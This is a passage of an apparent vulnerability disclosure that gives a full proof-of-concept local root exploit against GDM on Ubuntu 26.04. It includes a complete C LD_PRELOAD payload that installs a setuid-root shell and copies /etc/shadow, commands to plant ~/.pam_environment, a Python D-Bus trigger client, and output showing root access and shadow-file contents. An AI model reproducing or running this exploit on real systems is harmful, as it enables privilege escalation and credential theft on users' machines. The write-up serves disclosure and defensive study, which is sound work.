+<path fill="#f6e6cf" stroke="#c2611f" d="M105.78,-396C105.78,-396 25.5,-396 25.5,-396 19.5,-396 13.5,-390 13.5,-384 13.5,-384 13.5,-372 13.5,-372 13.5,-366 19.5,-360 25.5,-360 25.5,-360 105.78,-360 105.78,-360 111.78,-360 117.78,-366 117.78,-372 117.78,-372 117.78,-384 117.78,-384 117.78,-390 111.78,-396 105.78,-396"/>
+<text xml:space="preserve" text-anchor="middle" x="65.64" y="-381.25" font-family="Carlito" font-size="10.00">hexxit writes</text>
+<text xml:space="preserve" text-anchor="middle" x="65.64" y="-368.5" font-family="Carlito" font-size="10.00">~/.pam_environment</text>
+</g>
+<g id="node2" class="node">
+<title>b</title>
+<path fill="#f6e6cf" stroke="#c2611f" d="M97.16,-336C97.16,-336 34.12,-336 34.12,-336 28.12,-336 22.12,-330 22.12,-324 22.12,-324 22.12,-312 22.12,-312 22.12,-306 28.12,-300 34.12,-300 34.12,-300 97.16,-300 97.16,-300 103.16,-300 109.16,-306 109.16,-312 109.16,-312 109.16,-324 109.16,-324 109.16,-330 103.16,-336 97.16,-336"/>
+<text xml:space="preserve" text-anchor="middle" x="65.64" y="-321.25" font-family="Carlito" font-size="10.00">pam_env at login</text>
+<text xml:space="preserve" text-anchor="middle" x="65.64" y="-308.5" font-family="Carlito" font-size="10.00">pam_putenv()</text>
+</g>
+<g id="edge1" class="edge">
+<title>a&#45;&gt;b</title>
+<path fill="none" stroke="#8a6a4a" d="M65.64,-359.6C65.64,-354.9 65.64,-349.71 65.64,-344.65"/>
+<polygon fill="#8a6a4a" stroke="#8a6a4a" points="68.09,-344.9 65.64,-337.9 63.19,-344.9 68.09,-344.9"/>
+</g>
+<g id="node3" class="node">
+<title>c</title>
+<path fill="#f6e6cf" stroke="#c2611f" d="M98.66,-276C98.66,-276 32.62,-276 32.62,-276 26.62,-276 20.62,-270 20.62,-264 20.62,-264 20.62,-252 20.62,-252 20.62,-246 26.62,-240 32.62,-240 32.62,-240 98.66,-240 98.66,-240 104.66,-240 110.66,-246 110.66,-252 110.66,-252 110.66,-264 110.66,-264 110.66,-270 104.66,-276 98.66,-276"/>
+<text xml:space="preserve" text-anchor="middle" x="65.64" y="-261.25" font-family="Carlito" font-size="10.00">outer root worker</text>
+<text xml:space="preserve" text-anchor="middle" x="65.64" y="-248.5" font-family="Carlito" font-size="10.00">pam_getenvlist()</text>
+</g>
+<g id="edge2" class="edge">
+<title>b&#45;&gt;c</title>
+<path fill="none" stroke="#8a6a4a" d="M65.64,-299.6C65.64,-294.9 65.64,-289.71 65.64,-284.65"/>
+<polygon fill="#8a6a4a" stroke="#8a6a4a" points="68.09,-284.9 65.64,-277.9 63.19,-284.9 68.09,-284.9"/>
+</g>
+<g id="node4" class="node">
+<title>d</title>
+<path fill="#f6e6cf" stroke="#c2611f" d="M102.03,-216C102.03,-216 29.25,-216 29.25,-216 23.25,-216 17.25,-210 17.25,-204 17.25,-204 17.25,-192 17.25,-192 17.25,-186 23.25,-180 29.25,-180 29.25,-180 102.03,-180 102.03,-180 108.03,-180 114.03,-186 114.03,-192 114.03,-192 114.03,-204 114.03,-204 114.03,-210 108.03,-216 102.03,-216"/>
+<text xml:space="preserve" text-anchor="middle" x="65.64" y="-201.25" font-family="Carlito" font-size="10.00">nested GdmSession</text>
+<text xml:space="preserve" text-anchor="middle" x="65.64" y="-188.5" font-family="Carlito" font-size="10.00">REAUTHENTICATE</text>
+</g>
+<g id="edge3" class="edge">
+<title>c&#45;&gt;d</title>
+<path fill="none" stroke="#8a6a4a" d="M65.64,-239.6C65.64,-234.9 65.64,-229.71 65.64,-224.65"/>
+<polygon fill="#8a6a4a" stroke="#8a6a4a" points="68.09,-224.9 65.64,-217.9 63.19,-224.9 68.09,-224.9"/>
+</g>
+<g id="node5" class="node">
+<title>e</title>
+<path fill="#f6e6cf" stroke="#c2611f" d="M119.28,-156C119.28,-156 12,-156 12,-156 6,-156 0,-150 0,-144 0,-144 0,-132 0,-132 0,-126 6,-120 12,-120 12,-120 119.28,-120 119.28,-120 125.28,-120 131.28,-126 131.28,-132 131.28,-132 131.28,-144 131.28,-144 131.28,-150 125.28,-156 119.28,-156"/>
+<text xml:space="preserve" text-anchor="middle" x="65.64" y="-141.25" font-family="Carlito" font-size="10.00">g_spawn_async_with_pipes</text>
+<text xml:space="preserve" text-anchor="middle" x="65.64" y="-128.5" font-family="Carlito" font-size="10.00">environment, no filter</text>
+</g>
+<g id="edge4" class="edge">
+<title>d&#45;&gt;e</title>
+<path fill="none" stroke="#8a6a4a" d="M65.64,-179.6C65.64,-174.9 65.64,-169.71 65.64,-164.65"/>
+<polygon fill="#8a6a4a" stroke="#8a6a4a" points="68.09,-164.9 65.64,-157.9 63.19,-164.9 68.09,-164.9"/>
+</g>
+<g id="node6" class="node">
+<title>f</title>
+<path fill="#f6e6cf" stroke="#c2611f" d="M89.28,-96C89.28,-96 42,-96 42,-96 36,-96 30,-90 30,-84 30,-84 30,-72 30,-72 30,-66 36,-60 42,-60 42,-60 89.28,-60 89.28,-60 95.28,-60 101.28,-66 101.28,-72 101.28,-72 101.28,-84 101.28,-84 101.28,-90 95.28,-96 89.28,-96"/>
+<text xml:space="preserve" text-anchor="middle" x="65.64" y="-81.25" font-family="Carlito" font-size="10.00">ld.so honors</text>
+<text xml:space="preserve" text-anchor="middle" x="65.64" y="-68.5" font-family="Carlito" font-size="10.00">LD_PRELOAD</text>
+</g>
+<g id="edge5" class="edge">
+<title>e&#45;&gt;f</title>
+<path fill="none" stroke="#8a6a4a" d="M65.64,-119.6C65.64,-114.9 65.64,-109.71 65.64,-104.65"/>
+<polygon fill="#8a6a4a" stroke="#8a6a4a" points="68.09,-104.9 65.64,-97.9 63.19,-104.9 68.09,-104.9"/>
+</g>
+<g id="node7" class="node">
+<title>g</title>
+<path fill="#f2c9c9" stroke="#a51f1f" d="M96.03,-36C96.03,-36 35.25,-36 35.25,-36 29.25,-36 23.25,-30 23.25,-24 23.25,-24 23.25,-12 23.25,-12 23.25,-6 29.25,0 35.25,0 35.25,0 96.03,0 96.03,0 102.03,0 108.03,-6 108.03,-12 108.03,-12 108.03,-24 108.03,-24 108.03,-30 102.03,-36 96.03,-36"/>
+<text xml:space="preserve" text-anchor="middle" x="65.64" y="-21.25" font-family="Carlito" font-size="10.00">constructor runs</text>
+<text xml:space="preserve" text-anchor="middle" x="65.64" y="-8.5" font-family="Carlito" font-size="10.00">eas euid 0</text>
+</g>
+<g id="edge6" class="edge">
+<title>f&#45;&gt;g</title>
+<path fill="none" stroke="#8a6a4a" d="M65.64,-59.6C65.64,-54.9 65.64,-49.71 65.64,-44.65"/>
+<polygon fill="#8a6a4a" stroke="#8a6a4a" points="68.09,-44.9 65.64,-37.9 63.19,-44.9 68.09,-44.9"/>
+</g>
+</g>
+</svg>
+</div><figcaption><span class="figlabel">Figure 1.</span> A user-owned PAM file becomes the environment of a root exec; each hand-off copies the vector without filtering.</figcaption></figure>
+<h2 id="lab-setup">Lab setup</h2>
+<h3 id="environment-conditions">Environment conditions</h3>
+<ul>
+<li>Ubuntu 26.04.1 LTS, kernel <code>7.0.0-42-generic</code>, GNOME 50.1 on Wayland (default latest Ubuntu release).</li>
+<li>GDM is the display manager and a graphical session for <code>hexxit</code> is active (default on the latest Ubuntu release).</li>
+</ul>
+<h3 id="users">Users</h3>
+<table>
+<thead>
+<tr>
+<th>User</th>
+<th style="text-align: right;">UID</th>
+<th>Groups</th>
+<th>Password</th>
+<th>Role</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>root</code></td>
+<td style="text-align: right;">0</td>
+<td><code>root</code></td>
+<td>none</td>
+<td>default administrator (target)</td>
+</tr>
+<tr>
+<td><code>hexxit</code></td>
+<td style="text-align: right;">1000</td>
+<td><code>adm,cdrom,dip,plugdev,users,lpadmin</code></td>
+<td><code>password</code></td>
+<td>unprivileged desktop user (attacker)</td>
+</tr>
+</tbody>
+</table>
+<h2 id="proof-of-concept">Proof of concept</h2>
+<h3 id="step-1-build-the-preload-payload">Step 1: build the preload payload</h3>
+<p>The payload is a shared object whose constructor checks for euid 0, drops the preload variable to avoid recursion, and writes root-owned proof files. It then installs a setuid-root copy of a shell and copies <code>/etc/shadow</code>.</p>
+<div class="codeblock"><div class="code-head"><span class="code-lang">c</span><span class="code-title">exploits/gdm_reauth_pwn.c</span></div><pre><code class="language-c"><span class="cp">#define _GNU_SOURCE</span>
+<span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;unistd.h&gt;</span>
+<span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;stdlib.h&gt;</span>
+<span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;stdio.h&gt;</span>
+<span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;fcntl.h&gt;</span>
+<span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;sys/stat.h&gt;</span>
+<span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;sys/types.h&gt;</span>
+
+<span class="k">static</span><span class="w"> </span><span class="kt">void</span><span class="w"> </span><span class="nf">__attribute__</span><span class="p">((</span><span class="n">constructor</span><span class="p">))</span><span class="w"> </span><span class="n">gdm_root_payload</span><span class="p">(</span><span class="kt">void</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">geteuid</span><span class="p">()</span><span class="w"> </span><span class="o">!=</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span>
+<span class="w">        </span><span class="k">return</span><span class="p">;</span>
+<span class="w">    </span><span class="cm">/* Avoid recursive preload in children spawned by system(). */</span>
+<span class="w">    </span><span class="n">unsetenv</span><span class="p">(</span><span class="s">&quot;LD_PRELOAD&quot;</span><span class="p">);</span>
+<span class="w">    </span><span class="n">setgid</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>
+<span class="w">    </span><span class="n">setuid</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>
+
+<span class="w">    </span><span class="kt">int</span><span class="w"> </span><span class="n">fd</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">open</span><span class="p">(</span><span class="s">&quot;/home/hexxit/gdm-root-proof2&quot;</span><span class="p">,</span><span class="w"> </span><span class="n">O_WRONLY</span><span class="o">|</span><span class="n">O_CREAT</span><span class="o">|</span><span class="n">O_TRUNC</span><span class="p">,</span><span class="w"> </span><span class="mo">0644</span><span class="p">);</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">fd</span><span class="w"> </span><span class="o">&gt;=</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">dprintf</span><span class="p">(</span><span class="n">fd</span><span class="p">,</span><span class="w"> </span><span class="s">&quot;euid=%d uid=%d gid=%d pid=%d ppid=%d</span><span class="se">\n</span><span class="s">&quot;</span><span class="p">,</span>
+<span class="w">                </span><span class="n">geteuid</span><span class="p">(),</span><span class="w"> </span><span class="n">getuid</span><span class="p">(),</span><span class="w"> </span><span class="n">getgid</span><span class="p">(),</span><span class="w"> </span><span class="n">getpid</span><span class="p">(),</span><span class="w"> </span><span class="n">getppid</span><span class="p">());</span>
+<span class="w">        </span><span class="n">close</span><span class="p">(</span><span class="n">fd</span><span class="p">);</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">    </span><span class="cm">/* Real root escalation primitive: setuid-root shell + shadow proof. */</span>
+<span class="w">    </span><span class="n">system</span><span class="p">(</span><span class="s">&quot;cp /home/hexxit/rootsh /home/hexxit/rootsh2; &quot;</span>
+<span class="w">           </span><span class="s">&quot;chown root:root /home/hexxit/rootsh2; &quot;</span>
+<span class="w">           </span><span class="s">&quot;chmod 4755 /home/hexxit/rootsh2; &quot;</span>
+<span class="w">           </span><span class="s">&quot;id &gt; /home/hexxit/gdm-root-id2 2&gt;&amp;1; &quot;</span>
+<span class="w">           </span><span class="s">&quot;cp /etc/shadow /home/hexxit/gdm-root-shadow2 2&gt;/dev/null; &quot;</span>
+<span class="w">           </span><span class="s">&quot;chmod 644 /home/hexxit/gdm-root-id2 /home/hexxit/gdm-root-shadow2 2&gt;/dev/null&quot;</span><span class="p">);</span>
+<span class="p">}</span>
+</code></pre></div>
+<p><code>/home/hexxit/rootsh</code> is a plain copy of <code>/bin/sh</code> prepared by the setup script. <code>/home</code> is ext4 which honors setuid.</p>
+<h3 id="step-2-plant-the-pam-environment-file">Step 2: plant the PAM environment file</h3>
+<div class="codeblock"><div class="code-head"><span class="code-lang">bash</span><span class="code-title">BASH</span></div><pre><code class="language-bash"><span class="c1"># 1. Compile the payload as the victim user.</span>
+gcc<span class="w"> </span>-shared<span class="w"> </span>-fPIC<span class="w"> </span>-O2<span class="w"> </span>-o<span class="w"> </span>/home/hexxit/pwn.so<span class="w"> </span>/home/hexxit/poc/gdm_reauth_pwn.c
+
+<span class="c1"># 2. Write the pam_env.conf-syntax file. It is user-owned and mode 0644.</span>
+<span class="nb">printf</span><span class="w"> </span><span class="s1">&#39;LD_PRELOAD DEFAULT=/home/hexxit/pwn.so\nGDM_PWN DEFAULT=marker123\n&#39;</span><span class="w"> </span><span class="se">&#62; /home/hexxit/.pam_environment</span>
+chmod<span class="w"> </span><span class="m">0644</span><span class="w"> </span>/home/hexxit/.pam_environment
+
+<span class="c1"># 3. Prepare the shell that the payload will turn into a setuid helper.</span>
+cp<span class="w"> </span>/bin/sh<span class="w"> </span>/home/hexxit/rootsh
+</code></pre></div>
+<p>The <code>DEFAULT=</code> form is <code>pam_env</code>'s syntax for a value that is used when the variable is not already set. The file is read after <code>pam_env</code> drops to the user's credentials, so writing it requires no privilege.</p>
+<h3 id="step-3-perform-the-one-login">Step 3: perform the one login</h3>
+<p>Log out of GNOME and log back in as <code>hexxit</code> with the account password, or reboot. This is the only precondition, and it is an ordinary action by the account owner.</p>
+<p>After the login, the session environment contains the planted variables:</p>
+<div class="codeblock"><div class="code-head"><span class="code-lang">console</span><span class="code-title">CONSOLE</span></div><pre><code class="language-console"><span class="gp">$ </span>env<span class="w"> </span><span class="p">|</span><span class="w"> </span>grep<span class="w"> </span>-E<span class="w"> </span><span class="s1">&#39;LD_PRELOAD|GDM_PWN&#39;</span>
+<span class="go">LD_PRELOAD=/home/hexxit/pwn.so</span>
+<span class="go">GDM_PWN=marker123</span>
+</code></pre></div>
+<h3 id="step-4-open-the-channel-and-start-verification">Step 4: open the channel and start verification</h3>
+<p>Run this as <code>hexxit</code>. <code>systemd-run --user --scope</code> supplies a process with no logind session, so GDM's fallback maps the caller to the active graphical session.</p>
+<div class="codeblock"><div class="code-head"><span class="code-lang">bash</span><span class="code-title">BASH</span></div><pre><code class="language-bash">$ <span class="nv">XDG_RUNTIME_DIR</span><span class="o">=</span>/run/user/1000<span class="w"> </span><span class="se">\</span>
+<span class="nv">DBUS_SESSION_BUS_ADDRESS</span><span class="o">=</span>unix:path<span class="o">=</span>/run/user/1000/bus<span class="w"> </span><span class="se">\</span>
+systemd-run<span class="w"> </span>--user<span class="w"> </span>--scope<span class="w"> </span>--quiet<span class="w"> </span>--unit<span class="o">=</span>reauthpwn<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>python3<span class="w"> </span>-u<span class="w"> </span>/home/hexxit/poc/gdm_client.py<span class="w"> </span>gdm-launch-environment<span class="w"> </span>root
+</code></pre></div>
+<p>The client performs the two calls that matter:</p>
+<div class="codeblock"><div class="code-head"><span class="code-lang">python</span><span class="code-title">exploits/gdm_client.py (excerpt)</span></div><pre><code class="language-python"><span class="n">r</span><span class="o">=</span><span class="n">bus</span><span class="o">.</span><span class="n">call_sync</span><span class="p">(</span><span class="n">SVC</span><span class="p">,</span> <span class="n">MPATH</span><span class="p">,</span> <span class="n">SVC</span><span class="o">+</span><span class="s1">&#39;.Manager&#39;</span><span class="p">,</span><span class="s1">&#39;OpenReauthenticationChannel&#39;</span><span class="p">,</span>
+                <span class="n">GLib</span><span class="o">.</span><span class="n">Variant</span><span class="p">(</span><span class="s1">&#39;(s)&#39;</span><span class="p">,(</span><span class="s1">&#39;hexxit&#39;</span><span class="p">,)),</span> <span class="n">GLib</span><span class="o">.</span><span class="n">VariantType</span><span class="p">(</span><span class="s1">&#39;(s)&#39;</span><span class="p">),</span>
+                <span class="n">Gio</span><span class="o">.</span><span class="n">DBusCallFlags</span><span class="o">.</span><span class="n">NONE</span><span class="p">,</span> <span class="mi">15000</span><span class="p">,</span> <span class="kc">None</span><span class="p">)</span>
+<span class="n">addr</span><span class="o">=</span><span class="n">r</span><span class="o">.</span><span class="n">unpack</span><span class="p">()[</span><span class="mi">0</span><span class="p">]</span>
+<span class="n">conn</span><span class="o">=</span><span class="n">Gio</span><span class="o">.</span><span class="n">DBusConnection</span><span class="o">.</span><span class="n">new_for_address_sync</span><span class="p">(</span>
+    <span class="n">addr</span><span class="p">,</span> <span class="n">Gio</span><span class="o">.</span><span class="n">DBusConnectionFlags</span><span class="o">.</span><span class="n">AUTHENTICATION_CLIENT</span><span class="p">,</span> <span class="kc">None</span><span class="p">,</span> <span class="kc">None</span><span class="p">)</span>
+<span class="o">...</span>
+<span class="n">call</span><span class="p">(</span><span class="n">UV</span><span class="p">,</span><span class="s1">&#39;BeginVerificationForUser&#39;</span><span class="p">,</span><span class="n">GLib</span><span class="o">.</span><span class="n">Variant</span><span class="p">(</span><span class="s1">&#39;(ss)&#39;</span><span class="p">,(</span><span class="n">service</span><span class="p">,</span><span class="n">user</span><span class="p">)),</span>
+     <span class="n">on_call</span><span class="p">,</span><span class="s1">&#39;BeginVerificationForUser&#39;</span><span class="p">)</span>
+</code></pre></div>
+<figure class="graph"><div class="graph-body"><svg role="img" style="max-width:100%;height:auto" width="159pt" height="517pt"
+ viewBox="0.00 0.00 159.00 517.00" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">
+<g id="graph0" class="graph" transform="scale(1 1) rotate(0) translate(8.64 508.64)">
+<title>trigger</title>
+<g id="node1" class="node">
+<title>a</title>
+<path fill="#f6e6cf" stroke="#c2611f" d="M105.03,-500C105.03,-500 36.75,-500 36.75,-500 30.75,-500 24.75,-494 24.75,-488 24.75,-488 24.75,-476 24.75,-476 24.75,-470 30.75,-464 36.75,-464 36.75,-464 105.03,-464 105.03,-464 111.03,-464 117.03,-470 117.03,-476 117.03,-476 117.03,-488 117.03,-488 117.03,-494 111.03,-500 105.03,-500"/>
+<text xml:space="preserve" text-anchor="middle" x="70.89" y="-485.25" font-family="Carlito" font-size="10.00">hexxit process</text>
+<text xml:space="preserve" text-anchor="middle" x="70.89" y="-472.5" font-family="Carlito" font-size="10.00">(no logind session)</text>
+</g>
+<g id="node2" class="node">
+<title>b</title>
+<path fill="#f6e6cf" stroke="#c2611f" d="M106.16,-442C106.16,-442 35.62,-442 35.62,-442 29.62,-442 23.62,-436 23.62,-430 23.62,-430 23.62,-418 23.62,-418 23.62,-412 29.62,-406 35.62,-406 35.62,-406 106.16,-406 106.16,-406 112.16,-406 118.16,-412 118.16,-418 118.16,-418 118.16,-430 118.16,-430 118.16,-436 112.16,-442 106.16,-442"/>
+<text xml:space="preserve" text-anchor="middle" x="70.89" y="-427.25" font-family="Carlito" font-size="10.00">systemd&#45;run &#45;&#45;user</text>
+<text xml:space="preserve" text-anchor="middle" x="70.89" y="-414.5" font-family="Carlito" font-size="10.00">&#45;&#45;scope</text>
+</g>
+<g id="edge1" class="edge">
+<title>a&#45;&gt;b</title>
+<path fill="none" stroke="#8a6a4a" d="M70.89,-463.59C70.89,-459.44 70.89,-454.93 70.89,-450.5"/>
+<polygon fill="#8a6a4a" stroke="#8a6a4a" points="73.34,-450.72 70.89,-443.72 68.44,-450.72 73.34,-450.72"/>
+</g>
+<g id="node3" class="node">
+<title>c</title>
+<path fill="#f6e6cf" stroke="#c2611f" d="M129.78,-384C129.78,-384 12,-384 12,-384 6,-384 0,-378 0,-372 0,-372 0,-360 0,-360 0,-354 6,-348 12,-348 12,-348 129.78,-348 129.78,-348 135.78,-348 141.78,-354 141.78,-360 141.78,-360 141.78,-372 141.78,-372 141.78,-378 135.78,-384 129.78,-384"/>
+<text xml:space="preserve" text-anchor="middle" x="70.89" y="-369.25" font-family="Carlito" font-size="10.00">Manager.</text>
+<text xml:space="preserve" text-anchor="middle" x="70.89" y="-356.5" font-family="Carlito" font-size="10.00">OpenReauthenticationChannel</text>
+</g>
+<g id="edge2" class="edge">
+<title>b&#45;&gt;c</title>
+<path fill="none" stroke="#8a6a4a" d="M70.89,-405.59C70.89,-401.44 70.89,-396.93 70.89,-392.5"/>
+<polygon fill="#8a6a4a" stroke="#8a6a4a" points="73.34,-392.72 70.89,-385.72 68.44,-392.72 73.34,-392.72"/>
+</g>
+<g id="node4" class="node">
+<title>d</title>
+<path fill="#f6e6cf" stroke="#c2611f" d="M120.78,-326C120.78,-326 21,-326 21,-326 15,-326 9,-320 9,-314 9,-314 9,-302 9,-302 9,-296 15,-290 21,-290 21,-290 120.78,-290 120.78,-290 126.78,-290 132.78,-296 132.78,-302 132.78,-302 132.78,-314 132.78,-314 132.78,-320 126.78,-326 120.78,-326"/>
+<text xml:space="preserve" text-anchor="middle" x="70.89" y="-311.25" font-family="Carlito" font-size="10.00">gdm_find_display_session</text>
+<text xml:space="preserve" text-anchor="middle" x="70.89" y="-298.5" font-family="Carlito" font-size="10.00">fallback: active session</text>
+</g>
+<g id="edge3" class="edge">
+<title>c&#45;&gt;d</title>
+<path fill="none" stroke="#8a6a4a" d="M70.89,-347.59C70.89,-343.44 70.89,-338.93 70.89,-334.5"/>
+<polygon fill="#8a6a4a" stroke="#8a6a4a" points="73.34,-334.72 70.89,-327.72 68.44,-334.72 73.34,-334.72"/>
+</g>
+<g id="node5" class="node">
+<title>e</title>
+<path fill="#f6e6cf" stroke="#c2611f" d="M101.66,-268C101.66,-268 40.12,-268 40.12,-268 34.12,-268 28.12,-262 28.12,-256 28.12,-256 28.12,-244 28.12,-244 28.12,-238 34.12,-232 40.12,-232 40.12,-232 101.66,-232 101.66,-232 107.66,-232 113.66,-238 113.66,-244 113.66,-244 113.66,-256 113.66,-256 113.66,-262 107.66,-268 101.66,-268"/>
+<text xml:space="preserve" text-anchor="middle" x="70.89" y="-253.25" font-family="Carlito" font-size="10.00">outer worker</text>
+<text xml:space="preserve" text-anchor="middle" x="70.89" y="-240.5" font-family="Carlito" font-size="10.00">pam_getenvlist()</text>
+</g>
+<g id="edge4" class="edge">
+<title>d&#45;&gt;e</title>
+<path fill="none" stroke="#8a6a4a" d="M70.89,-289.59C70.89,-285.44 70.89,-280.93 70.89,-276.5"/>
+<polygon fill="#8a6a4a" stroke="#8a6a4a" points="73.34,-276.72 70.89,-269.72 68.44,-276.72 73.34,-276.72"/>
+</g>
+<g id="node6" class="node">
+<title>f</title>
+<path fill="#f6e6cf" stroke="#c2611f" d="M99.78,-210C99.78,-210 42,-210 42,-210 36,-210 30,-204 30,-198 30,-198 30,-186 30,-186 30,-180 36,-174 42,-174 42,-174 99.78,-174 99.78,-174 105.78,-174 111.78,-180 111.78,-186 111.78,-186 111.78,-198 111.78,-198 111.78,-204 105.78,-210 99.78,-210"/>
+<text xml:space="preserve" text-anchor="middle" x="70.89" y="-195.25" font-family="Carlito" font-size="10.00">private socket</text>
+<text xml:space="preserve" text-anchor="middle" x="70.89" y="-182.5" font-family="Carlito" font-size="10.00">0666, uid check</text>
+</g>
+<g id="edge5" class="edge">
+<title>e&#45;&gt;f</title>
+<path fill="none" stroke="#8a6a4a" d="M70.89,-231.59C70.89,-227.44 70.89,-222.93 70.89,-218.5"/>
+<polygon fill="#8a6a4a" stroke="#8a6a4a" points="73.34,-218.72 70.89,-211.72 68.44,-218.72 73.34,-218.72"/>
+</g>
+<g id="node7" class="node">
+<title>g</title>
+<path fill="#f6e6cf" stroke="#c2611f" d="M118.53,-152C118.53,-152 23.25,-152 23.25,-152 17.25,-152 11.25,-146 11.25,-140 11.25,-140 11.25,-128 11.25,-128 11.25,-122 17.25,-116 23.25,-116 23.25,-116 118.53,-116 118.53,-116 124.53,-116 130.53,-122 130.53,-128 130.53,-128 130.53,-140 130.53,-140 130.53,-146 124.53,-152 118.53,-152"/>
+<text xml:space="preserve" text-anchor="middle" x="70.89" y="-137.25" font-family="Carlito" font-size="10.00">UserVerifier.</text>
+<text xml:space="preserve" text-anchor="middle" x="70.89" y="-124.5" font-family="Carlito" font-size="10.00">BeginVerificationForUser</text>
+</g>
+<g id="edge6" class="edge">
+<title>f&#45;&gt;g</title>
+<path fill="none" stroke="#8a6a4a" d="M70.89,-173.59C70.89,-169.44 70.89,-164.93 70.89,-160.5"/>
+<polygon fill="#8a6a4a" stroke="#8a6a4a" points="73.34,-160.72 70.89,-153.72 68.44,-160.72 73.34,-160.72"/>
+</g>
+<g id="node8" class="node">
+<title>h</title>
+<path fill="#f6e6cf" stroke="#c2611f" d="M107.28,-94C107.28,-94 34.5,-94 34.5,-94 28.5,-94 22.5,-88 22.5,-82 22.5,-82 22.5,-70 22.5,-70 22.5,-64 28.5,-58 34.5,-58 34.5,-58 107.28,-58 107.28,-58 113.28,-58 119.28,-64 119.28,-70 119.28,-70 119.28,-82 119.28,-82 119.28,-88 113.28,-94 107.28,-94"/>
+<text xml:space="preserve" text-anchor="middle" x="70.89" y="-79.25" font-family="Carlito" font-size="10.00">nested worker exec</text>
+<text xml:space="preserve" text-anchor="middle" x="70.89" y="-66.5" font-family="Carlito" font-size="10.00">as uid 0</text>
+</g>
+<g id="edge7" class="edge">
+<title>g&#45;&gt;h</title>
+<path fill="none" stroke="#8a6a4a" d="M70.89,-115.59C70.89,-111.44 70.89,-106.93 70.89,-102.5"/>
+<polygon fill="#8a6a4a" stroke="#8a6a4a" points="73.34,-102.72 70.89,-95.72 68.44,-102.72 73.34,-102.72"/>
+</g>
+<g id="node9" class="node">
+<title>i</title>
+<path fill="#f2c9c9" stroke="#a51f1f" d="M101.28,-36C101.28,-36 40.5,-36 40.5,-36 34.5,-36 28.5,-30 28.5,-24 28.5,-24 28.5,-12 28.5,-12 28.5,-6 34.5,0 40.5,0 40.5,0 101.28,0 101.28,0 107.28,0 113.28,-6 113.28,-12 113.28,-12 113.28,-24 113.28,-24 113.28,-30 107.28,-36 101.28,-36"/>
+<text xml:space="preserve" text-anchor="middle" x="70.89" y="-21.25" font-family="Carlito" font-size="10.00">LD_PRELOAD .so</text>
+<text xml:space="preserve" text-anchor="middle" x="70.89" y="-8.5" font-family="Carlito" font-size="10.00">before PAM</text>
+</g>
+<g id="edge8" class="edge">
+<title>h&#45;&gt;i</title>
+<path fill="none" stroke="#8a6a4a" d="M70.89,-57.59C70.89,-53.44 70.89,-48.93 70.89,-44.5"/>
+<polygon fill="#8a6a4a" stroke="#8a6a4a" points="73.34,-44.72 70.89,-37.72 68.44,-44.72 73.34,-44.72"/>
+</g>
+</g>
+</svg>
+</div><figcaption><span class="figlabel">Figure 2.</span> Trigger and sink. The unprivileged client reaches the root worker through the private socket; pam_getenvlist() supplies the environment that the nested exec inherits.</figcaption></figure>
+<h3 id="step-5-read-the-root-proof">Step 5: read the root proof</h3>
+<p>The weaponized run's proof files are root-owned:</p>
+<div class="codeblock"><div class="code-head"><span class="code-lang">console</span><span class="code-title">CONSOLE</span></div><pre><code class="language-console"><span class="gp">$ </span>cat<span class="w"> </span>/home/hexxit/gdm-root-proof2
+<span class="go">euid=0 uid=0 gid=0 pid=69971 ppid=43598</span>
+<span class="gp">$ </span>cat<span class="w"> </span>/home/hexxit/gdm-root-id2
+<span class="go">uid=0(root) gid=0(root) groups=0(root),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),100(users),111(lpadmin),114(lxd),1000(hexxit)</span>
+<span class="gp">$ </span>ls<span class="w"> </span>-l<span class="w"> </span>/home/hexxit/gdm-root-proof2<span class="w"> </span>/home/hexxit/gdm-root-id2
+<span class="go">-rw-r--r-- 1 root root  40 ... /home/hexxit/gdm-root-proof2</span>
+<span class="go">-rw-r--r-- 1 root root 131 ... /home/hexxit/gdm-root-id2</span>
+</code></pre></div>
+<p><code>euid=0</code> is the privilege boundary. The payload also calls <code>setgid(0)</code> and <code>setuid(0)</code>, so the proof shows gid 0 as well. The weaponized run installed a setuid-root shell under <code>/home</code> and produced the same identity from a plain shell:</p>
+<div class="pagebreak"></div>
+
+<div class="codeblock"><div class="code-head"><span class="code-lang">console</span><span class="code-title">CONSOLE</span></div><pre><code class="language-console"><span class="gp">$ </span>/home/hexxit/rootsh2<span class="w"> </span>/bin/sh<span class="w"> </span>-c<span class="w"> </span><span class="s1">&#39;id; head -1 /etc/shadow&#39;</span>
+<span class="go">uid=0(root) gid=0(root) groups=0(root),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),100(users),111(lpadmin),114(lxd),1000(hexxit)</span>
+<span class="go">root:*:20691:0:99999:7:::</span>
+</code></pre></div>
+<h3 id="step-6-repeat-and-clean-up">Step 6: repeat and clean up</h3>
+<p>Any later process of the same user can repeat step 4 on any session that started after the file was planted. To stop the demonstration, remove <code>~/.pam_environment</code> and <code>~/pwn.so</code>, remove the setuid helper, and log in again so a clean session environment is captured.</p>
+<h2 id="impact">Impact</h2>
+<p>Arbitrary code execution as root on the default Ubuntu 26.04 GDM desktop. The payload read <code>/etc/shadow</code>, wrote root-owned proof files, and installed a setuid-root shell. No <code>sudo</code>, <code>pkexec</code>, polkit authentication, password, or race was needed at trigger time.</p>
